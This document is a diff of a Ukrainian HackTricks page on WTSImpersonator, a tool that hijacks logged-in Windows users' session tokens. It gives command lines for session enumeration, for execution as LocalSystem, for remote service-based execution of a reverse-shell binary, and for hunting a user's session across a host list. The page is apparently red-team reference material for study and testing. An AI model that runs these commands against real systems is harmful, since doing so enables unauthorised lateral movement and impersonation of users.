@@ -1,51 +1,53 @@
-# WTS Impersonator
+# <span class="translation-source-anchor" id="wts-impersonator"></span>Імітатор WTS
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**WTSImpersonator**, автор Omri Baso, використовує API Windows Terminal Services, доступні через іменований RPC pipe `\\pipe\LSM_API_service`, щоб перелічувати сеанси авторизованих користувачів і запускати процес із токеном вибраного користувача. Він підтримує локальне перелічення та виконання, а також віддалені робочі процеси на основі служб.<sup>[[1]](#references)</sup>
+**WTSImpersonator** від Omri Baso використовує API Windows Terminal Services, доступні через іменований канал RPC `\\pipe\LSM_API_service`, щоб перелічувати сеанси користувачів, які ввійшли в систему, і запускати процес із токеном вибраного користувача. Він підтримує локальне перерахування та виконання, а також віддалені сценарії на основі служб.<sup>[[1]](#references)</sup>
 
-## Основна функціональність
+## <span class="translation-source-anchor" id="core-functionality"></span>Основні функції
 
-Його локальний процес виконання використовує таку послідовність API:<sup>[[1]](#references)[[2]](#references)</sup>
+У локальному сценарії виконання використовується така послідовність викликів API:<sup>[[1]](#references)[[2]](#references)</sup>
+
 ```text
 WTSEnumerateSessionsA → WTSQuerySessionInformationA → WTSQueryUserToken → CreateProcessAsUserW
 ```
-## Модулі та використання
 
-- **Перелік користувачів:** інструмент може перелічувати сеанси на локальному або віддаленому хості.
+## <span class="translation-source-anchor" id="modules-and-usage"></span>Модулі та використання
 
-- Локально:
-```bash
-.\WTSImpersonator.exe -m enum
-```
-- Віддалено, указавши IP-адресу або ім'я хоста:
-```bash
-.\WTSImpersonator.exe -m enum -s 192.168.40.131
-```
+- **Перелік користувачів:** засіб може перелічувати сеанси на локальному або віддаленому хості.
 
-- **Виконання команд:** модулі `exec` і `exec-remote` потребують контексту служби. Microsoft зазначає, що `WTSQueryUserToken` вимагає запуску виклику від імені `LocalSystem` із привілеєм `SE_TCB_NAME`.<sup>[[2]](#references)</sup>
+  - Locally:
+    ```bash
+    .\WTSImpersonator.exe -m enum
+    ```
+  - Для віддаленого хоста вкажіть IP-адресу або ім’я вузла:
+    ```bash
+    .\WTSImpersonator.exe -m enum -s 192.168.40.131
+    ```
 
-- Локальне виконання команд:
-```bash
-.\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
-```
-- PsExec може запустити командний рядок `LocalSystem` для тестування:
-```bash
-.\PsExec64.exe -accepteula -s cmd.exe
-```
+- **Виконання команд:** для модулів `exec` і `exec-remote` потрібен контекст служби. У документації Microsoft зазначено, що для виклику `WTSQueryUserToken` потрібно запускатися від імені `LocalSystem` із привілеєм `SE_TCB_NAME`.<sup>[[2]](#references)</sup>
 
-- **Віддалене виконання команд:** віддалений режим створює службу на цільовому хості за робочим процесом, подібним до PsExec, і тому потребує прав на встановлення та запуск цієї служби.<sup>[[1]](#references)</sup>
+  - Локальне виконання команд:
+    ```bash
+    .\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
+    ```
+  - Для тестування PsExec може запустити командний рядок від імені `LocalSystem`:
+    ```bash
+    .\PsExec64.exe -accepteula -s cmd.exe
+    ```
 
-- Приклад:
-```bash
-.\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
-```
+- **Віддалене виконання команд:** віддалений режим створює службу на цільовому хості за сценарієм, подібним до PsExec, тому для цього потрібні права на встановлення та запуск цієї служби.<sup>[[1]](#references)</sup>
 
-- **Пошук користувачів:** модуль `user-hunter` здійснює пошук у списку хостів сеансу вказаного користувача та намагається виконати надану програму в цьому контексті.<sup>[[1]](#references)</sup>
-- Приклад використання:
-```bash
-.\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
-```
+  - Example:
+    ```bash
+    .\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
+    ```
+
+- **Пошук користувачів:** модуль `user-hunter` шукає сеанс указаного користувача на списку хостів і намагається виконати надану програму в контексті цього сеансу.<sup>[[1]](#references)</sup>
+  - Приклад використання:
+    ```bash
+    .\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
+    ```
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
